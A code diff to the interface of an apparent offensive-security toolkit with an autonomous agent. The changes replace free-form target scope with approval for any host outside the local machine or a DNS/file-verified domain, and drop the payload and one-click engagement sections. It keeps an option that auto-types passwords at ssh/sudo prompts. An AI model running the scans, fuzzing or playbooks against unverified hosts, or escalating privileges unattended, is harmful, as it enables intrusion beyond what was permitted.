       if (!summary) summary = "[" + middle.length + " earlier steps condensed]";
@@ -3882,11 +3596,12 @@ ${ollamaLine}`;
         }
         const tool = TOOLS[name];
         const host = addCall(name, args);
-        const foreign = guardOn() ? outOfScope(args) : [];
+        // Every permission mode: a host that is not this machine and not a verified domain needs approval.
+        const foreign = await foreignHosts(name, args);
         if ((tool.danger && perm() === "ask") || foreign.length) {
-          if (foreign.length) { const w = document.createElement("div"); w.className = "ag-step"; w.innerHTML = `<pre class="out ag-err">out-of-scope host ${esc(foreign.join(", "))} — approval required (edit scope in Settings)</pre>`; feed.appendChild(w); scroll(); }
+          if (foreign.length) { const w = document.createElement("div"); w.className = "ag-step"; w.innerHTML = `<pre class="out ag-err">${esc(foreign.join(", "))}: not this machine or a verified domain. Approval required (verify domains in Settings).</pre>`; feed.appendChild(w); scroll(); }
           const okay = await askApproval(name, args);
-          if (!okay || cancelled) { const res = { denied: true, note: foreign.length ? "out-of-scope host " + foreign.join(", ") + " denied" : "user denied this action" }; showResult(host, res); pushObs(name, res); continue; }
+          if (!okay || cancelled) { const res = { denied: true, note: foreign.length ? "the user denied reaching " + foreign.join(", ") + " (not this machine or a verified domain); do not try to reach it another way" : "user denied this action" }; showResult(host, res); pushObs(name, res); continue; }
         }
         stat.className = "run-status"; stat.textContent = `running ${name}...`;
         let result; try { result = await tool.run(args || {}); } catch (err) { result = { error: err.message }; }
@@ -4000,10 +3715,15 @@ ${ollamaLine}`;
         <div class="btns" style="margin-top:6px"><button class="btn sm" id="mcpsave">Save</button><button class="btn ghost sm" id="mcptest">Test connect</button><span class="run-status" id="mcpmsg"></span></div>
         <div id="mcplist" class="mono" style="margin-top:10px;font-size:.78rem;color:var(--txt-2);white-space:pre-wrap"></div>
       </div>
+      <div class="card" id="owncard"><div class="lbl">Verified domains</div>
+        <p class="muted" style="margin:0 0 10px;font-size:.82rem">Port scans, fuzzing and playbooks run against this machine and its own VMs and containers without proof. Anything else must be a domain you prove you own with a DNS record or a file on the site. A DNS record covers the domain and its subdomains.</p>
+        <div class="run-bar"><input class="in mono" id="own-dom" spellcheck="false" placeholder="example.com" style="flex:1"><button class="btn sm" id="own-get">Get proof record</button></div>
+        <div id="own-steps"></div>
+        <div class="btns" style="margin-top:8px"><button class="btn sm" id="own-verify2" hidden>Verify</button><span class="run-status" id="own-msg2"></span></div>
+        <div id="own-list" style="margin-top:10px"></div>
+      </div>
       <div class="card"><div class="lbl">Autonomy</div>
-        <p class="muted" style="margin:0 0 10px;font-size:.82rem">The agent auto-runs against in-scope targets; out-of-scope hosts always ask first (guardrails). Optionally route planning/verification to a separate model.</p>
-        <label class="pb-f" style="margin-bottom:8px"><span>In-scope hosts (comma-separated prefixes)</span><input class="in mono" id="scopein" spellcheck="false" placeholder="192.168.56.,127.0.0.1,localhost,10."></label>
-        <div class="set-row"><span class="muted">Guardrails (confirm out-of-scope)</span><span class="seg" id="guardseg"><button data-v="1">On</button><button data-v="0">Off</button></span></div>
+        <p class="muted" style="margin:0 0 10px;font-size:.82rem">A step that reaches a host other than this machine or a verified domain always asks first, in every permission mode. Optionally route planning/verification to a separate model.</p>
         <label class="pb-f" style="margin:8px 0 0"><span>Planner / verifier model (optional; blank = same as chat)</span><input class="in mono" id="plannerin" spellcheck="false" placeholder="e.g. llama3.1"></label>
         <label class="pb-f" style="margin:8px 0 0"><span>Context size (num_ctx; lower = faster, default 8192)</span><input class="in mono" id="nctxin" spellcheck="false" placeholder="8192"></label>
         <label class="pb-f" style="margin:8px 0 0"><span>Auto-answer password &mdash; typed at ssh/sudo/su prompts so the agent runs interactive commands unattended (lab creds, e.g. Kali = kali). Blank = disabled.</span><input class="in" id="autopass" type="password" spellcheck="false" placeholder="leave blank to disable"></label>
@@ -4071,13 +3791,42 @@ ${ollamaLine}`;
     ];
     { const pr = $("#mcppresets", el); if (pr) { pr.innerHTML = MCP_PRESETS.map((p, i) => `<button class="chip" data-mp="${i}">+ ${esc(p.label)}</button>`).join("");
       pr.onclick = (e) => { const b = e.target.closest("[data-mp]"); if (!b) return; let arr = []; try { arr = JSON.parse($("#mcpcfg", el).value.trim() || "[]"); if (!Array.isArray(arr)) arr = []; } catch (_) { arr = []; } arr.push(MCP_PRESETS[+b.dataset.mp].cfg); $("#mcpcfg", el).value = JSON.stringify(arr, null, 1); mcpMsg("", "added preset — edit paths/token then Save"); }; } }
-    // B5/B6: autonomy & scope settings.
-    { const sc = $("#scopein", el); if (sc) sc.value = localStorage.getItem("s_scope") || ""; }
+    // Verified domains (proof of ownership): get the record, verify, list, remove. All text escaped.
+    { const card = $("#owncard", el);
+      if (card && S.ownershipToken) {
+        const inp = $("#own-dom", card), steps = $("#own-steps", card), msg = $("#own-msg2", card), list = $("#own-list", card), vb = $("#own-verify2", card);
+        let pending = "";
+        wireOwnCopy(card);
+        const say = (cls, t) => { msg.className = "run-status " + (cls || ""); msg.textContent = t; };
+        const draw = async () => {
+          let r; try { r = await S.ownershipList(); } catch (_) { r = null; }
+          const ds = (r && r.domains) || [];
+          list.innerHTML = ds.length ? ds.map((d) => `<div class="set-row"><span><span class="mono">${esc(d.domain)}</span> <span class="muted">${d.method === "dns" ? "DNS record" : "file"}, ${esc(new Date(d.at).toLocaleDateString())}${d.current ? "" : ", checked again at the next scan"}</span></span><button class="btn ghost sm" data-rm="${esc(d.domain)}">Remove</button></div>`).join("")
+            : `<div class="muted" style="font-size:.82rem">No verified domains yet.</div>`;
+        };
+        $("#own-get", card).onclick = async () => {
+          const d = inp.value.trim(); if (!d) { inp.focus(); return; }
+          let t; try { t = await S.ownershipToken(d); } catch (e) { t = { ok: false, error: String((e && e.message) || e) }; }
+          if (!t || !t.ok) { steps.innerHTML = ""; vb.hidden = true; pending = ""; say("bad", (t && t.error) || "Enter a domain name, such as example.com."); return; }
+          pending = t.domain; steps.innerHTML = ownStepsHtml(t); vb.hidden = false; say("", "");
+        };
+        inp.onkeydown = (e) => { if (e.key === "Enter") $("#own-get", card).click(); };
+        vb.onclick = async () => {
+          if (!pending) return;
+          vb.disabled = true; say("", "Checking DNS and the file...");
+          let v; try { v = await S.ownershipVerify(pending); } catch (e) { v = { ok: false, reason: String((e && e.message) || e) }; }
+          vb.disabled = false;
+          if (v && v.ok) { say("ok", "Verified " + v.domain + " by " + (v.method === "dns" ? "DNS record" : "file") + "."); steps.innerHTML = ""; vb.hidden = true; inp.value = ""; pending = ""; draw(); }
+          else say("bad", (v && v.reason) || "No proof found yet. DNS changes can take a few minutes.");
+        };
+        list.onclick = async (e) => { const b = e.target.closest("[data-rm]"); if (!b) return; try { await S.ownershipRemove(b.dataset.rm); } catch (_) {} draw(); };
+        draw();
+      } }
+    // B5: autonomy settings.
     { const pl = $("#plannerin", el); if (pl) pl.value = localStorage.getItem("s_planner_model") || ""; }
     { const nc = $("#nctxin", el); if (nc) nc.value = localStorage.getItem("s_num_ctx") || ""; }
     { const ap = $("#autopass", el); if (ap) ap.value = DnSecrets.get("s_auto_pass") || ""; }
-    { const gs = $("#guardseg", el); if (gs) { const on = (localStorage.getItem("s_guard") ?? "1") === "1"; gs.querySelectorAll("button").forEach((b) => b.classList.toggle("on", (b.dataset.v === "1") === on)); gs.onclick = (e) => { const b = e.target.closest("button[data-v]"); if (!b) return; try { localStorage.setItem("s_guard", b.dataset.v); } catch (_) {} gs.querySelectorAll("button").forEach((x) => x.classList.toggle("on", x === b)); }; } }
-    { const b = $("#autosave", el); if (b) b.onclick = () => { try { localStorage.setItem("s_scope", $("#scopein", el).value.trim()); localStorage.setItem("s_planner_model", $("#plannerin", el).value.trim()); DnSecrets.set("s_auto_pass", $("#autopass", el).value); const nv = parseInt($("#nctxin", el).value.trim(), 10); if (nv >= 2048 && nv <= 131072) localStorage.setItem("s_num_ctx", String(nv)); else if (!$("#nctxin", el).value.trim()) localStorage.removeItem("s_num_ctx"); const m = $("#automsg", el); m.className = "run-status ok"; m.textContent = "saved (reopen Assistant to apply)"; setTimeout(() => (m.textContent = ""), 2500); } catch (_) {} }; }
+    { const b = $("#autosave", el); if (b) b.onclick = () => { try { localStorage.setItem("s_planner_model", $("#plannerin", el).value.trim()); DnSecrets.set("s_auto_pass", $("#autopass", el).value); const nv = parseInt($("#nctxin", el).value.trim(), 10); if (nv >= 2048 && nv <= 131072) localStorage.setItem("s_num_ctx", String(nv)); else if (!$("#nctxin", el).value.trim()) localStorage.removeItem("s_num_ctx"); const m = $("#automsg", el); m.className = "run-status ok"; m.textContent = "saved (reopen Assistant to apply)"; setTimeout(() => (m.textContent = ""), 2500); } catch (_) {} }; }
     { const b = $("#mcptest", el); if (b) b.onclick = async () => {
         let a; try { a = parseMcp(); } catch (e) { return mcpMsg("bad", "invalid JSON: " + e.message); }
         if (!S.mcpConnect) return mcpMsg("bad", "MCP unavailable in this build");
@@ -4223,7 +3972,7 @@ darknode api stop</code></pre>
           <li>A git checkpoint is taken before every change; <code>/undo</code> restores only what Nexus touched.</li>
           <li>With the local engine, your code and prompts never leave the machine.</li>
         </ul>
-        <p class="muted" style="font-size:.85rem">Authorized use only: use the recon, exploitation and lab tools solely on systems you own or have written permission to test.</p>
+        <p class="muted" style="font-size:.85rem">Use the scans and checks only on systems you own. Port scans, fuzzing and playbooks run against this machine, its own VMs and containers, or a domain you have verified in Settings.</p>
       </div>
 
       <div class="card" id="doc-about"><div class="lbl">About</div>
@@ -4251,7 +4000,7 @@ let curSec = "dash";
 // Per-section accent tint (does NOT override the user's chosen --acc; used for headings, active bar, page strip).
 const SECTION_HUE = {
   audit: "#38bdf8",
-  engagement: "#ff6b81", recon: "#ff6b81", scanner: "#ff6b81", fuzzer: "#ff6b81", tools: "#ff6b81", playbooks: "#ff6b81", payloads: "#ff6b81", exploits: "#ff6b81", lab: "#ff6b81",
+  recon: "#ff6b81", scanner: "#ff6b81", fuzzer: "#ff6b81", playbooks: "#ff6b81", exploits: "#ff6b81", lab: "#ff6b81",
   vms: "#38bdf8", cloud: "#38bdf8",
   http: "#2ee6a6", cve: "#2ee6a6", encode: "#2ee6a6", forensics: "#2ee6a6", refs: "#2ee6a6", wordlists: "#2ee6a6", loot: "#2ee6a6", notes: "#2ee6a6",
   arsenal: "#a78bfa", training: "#a78bfa",
@@ -4290,14 +4039,14 @@ function palFuzzy(hay, needle) {
 }
 function openPalette() {
   if ($("#pal")) return;
-  const secs = [["home", "Darknode AI (chat)"], ["dash", "Dashboard"], ["audit", "Workstation Audit (CIS Level 1 checks for this machine)"], ["flagship", "Web tools (CITADEL, PHANTOM, full darknode.ai catalog)"], ["runner", "Terminal"], ["engagement", "Autonomous engagement (one-click)"], ["recon", "Recon (DNS/WHOIS/headers)"], ["scanner", "Port scanner"], ["fuzzer", "Content fuzzer"], ["tools", "Tools"], ["playbooks", "Playbooks"], ["payloads", "Payloads"], ["exploits", "Exploit databases"], ["lab", "Practice targets (DVWA, Juice Shop...)"], ["vms", "Virtual machines (QEMU/KVM runner)"], ["cloud", "Cloud (AWS / GCP / Azure / K8s)"], ["wordlists", "Wordlists"], ["arsenal", "Arsenal (external tools)"], ["training", "Training (labs, CTF, bug bounty)"], ["http", "HTTP request"], ["cve", "CVE search"], ["encode", "Encode / decode / hash"], ["forensics", "File forensics (hash / entropy / strings / type)"], ["refs", "Reference (regex, status, ports)"], ["loot", "Loot"], ["notes", "Notes"], ["agent", "Agent (autonomous AI)"], ["api", "API (server & endpoints)"], ["settings", "Settings"]];
-  const items = [...secs.map(([s, n]) => ({ t: "sec", id: s, name: n, desc: "Go to " + n })), ...PLAYBOOKS.map((pb) => ({ t: "pb", id: pb.id, name: "Playbook: " + pb.name, desc: pb.desc })), ...TOOLS.map((tl) => ({ t: "tool", id: tl.id, name: tl.name, desc: tl.cat + " - " + tl.run }))];
+  const secs = [["home", "Darknode AI (chat)"], ["dash", "Dashboard"], ["audit", "Workstation Audit (CIS Level 1 checks for this machine)"], ["flagship", "Web tools (CITADEL, PHANTOM, full darknode.ai catalog)"], ["runner", "Terminal"], ["recon", "Recon (DNS/WHOIS/headers)"], ["scanner", "Port scanner"], ["fuzzer", "Content fuzzer"], ["playbooks", "Playbooks"], ["exploits", "Exploit databases"], ["lab", "Practice targets (DVWA, Juice Shop...)"], ["vms", "Virtual machines (QEMU/KVM runner)"], ["cloud", "Cloud (AWS / GCP / Azure / K8s)"], ["wordlists", "Wordlists"], ["arsenal", "Arsenal (external tools)"], ["training", "Training (labs, CTF, bug bounty)"], ["http", "HTTP request"], ["cve", "CVE search"], ["encode", "Encode / decode / hash"], ["forensics", "File forensics (hash / entropy / strings / type)"], ["refs", "Reference (regex, status, ports)"], ["loot", "Loot"], ["notes", "Notes"], ["agent", "Agent (autonomous AI)"], ["api", "API (server & endpoints)"], ["settings", "Settings"]];
+  const items = [...secs.map(([s, n]) => ({ t: "sec", id: s, name: n, desc: "Go to " + n })), ...PLAYBOOKS.map((pb) => ({ t: "pb", id: pb.id, name: "Playbook: " + pb.name, desc: pb.desc }))];
   const ov = document.createElement("div"); ov.id = "pal"; ov.className = "pal";
-  ov.innerHTML = `<div class="pal-box"><input class="pal-in" id="pal-in" placeholder="Jump to a section or run a tool..." spellcheck="false"><div class="pal-list" id="pal-list"></div></div>`;
+  ov.innerHTML = `<div class="pal-box"><input class="pal-in" id="pal-in" placeholder="Jump to a section or run a playbook..." spellcheck="false"><div class="pal-list" id="pal-list"></div></div>`;
   document.body.appendChild(ov);
   const inp = $("#pal-in", ov), list = $("#pal-list", ov); let sel = 0, f = items;
   const close = () => ov.remove();
-  const BADGE = { sec: "go", pb: "play", tool: "tool" };
+  const BADGE = { sec: "go", pb: "play" };
   function render(q) {
     const s = q.trim();
     f = s ? items.map((x) => ({ x, sc: palFuzzy(x.name + " " + x.desc, s) })).filter((o) => o.sc >= 0).sort((a, b) => b.sc - a.sc).slice(0, 60).map((o) => o.x) : items.slice(0, 60);
@@ -4305,7 +4054,7 @@ function openPalette() {
     list.innerHTML = f.map((x, i) => `<div class="pal-item${i === sel ? " sel" : ""}" data-i="${i}"><span class="pal-badge ${x.t}">${BADGE[x.t] || ""}</span><span class="pal-name">${esc(x.name)}</span><span class="pal-desc">${esc(x.desc)}</span></div>`).join("") || `<div class="pal-empty">No results</div>`;
     const a = list.querySelector(".sel"); if (a) a.scrollIntoView({ block: "nearest" });
   }
-  function runItem(i) { const x = f[i]; if (!x) return; close(); if (x.t === "sec") go(x.id); else if (x.t === "pb") { const pb = PLAYBOOKS.find((y) => y.id === x.id); go("runner", { cmd: wrapSave(playbookCmd(pb), "recon-" + pb.id) }); } else { const tl = TOOLS.find((y) => y.id === x.id); go("runner", { cmd: wrapSave(subTarget(tl.run), tl.id) }); } }
+  function runItem(i) { const x = f[i]; if (!x) return; close(); if (x.t === "sec") go(x.id); else if (x.t === "pb") runPlaybook(PLAYBOOKS.find((y) => y.id === x.id)); }
   inp.oninput = () => { sel = 0; render(inp.value); };
   inp.onkeydown = (e) => {
     if (e.key === "ArrowDown") { e.preventDefault(); sel = Math.min(sel + 1, f.length - 1); render(inp.value); }
